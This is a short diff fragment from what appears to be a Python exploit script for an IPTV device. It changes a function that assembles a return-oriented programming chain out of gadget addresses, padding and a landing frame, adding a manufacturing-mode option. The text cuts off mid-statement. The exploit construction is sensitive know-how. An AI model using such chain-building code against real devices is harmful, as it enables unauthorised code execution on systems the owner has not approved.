@@ -27,8 +27,8 @@ CHAIN_START_OFF = chain_start_offset()
 CHAIN_START = CHAIN_BASE + CHAIN_START_OFF
 
 
-def build_chain():
-    data, rop = iptv.build_data_and_chain(CHAIN_BASE)
+def build_chain(mfg_mode=False):
+    data, rop = iptv.build_data_and_chain(CHAIN_BASE, mfg_mode=mfg_mode)
     landing = struct.pack(">II", GADGETS["rest31"], 0)
     chain = data + b"\x00" * CHAIN_SCRATCH_SIZE + landing + rop
     if chain[CHAIN_START_OFF - 8 : CHAIN_START_OFF - 4] != struct.pack(
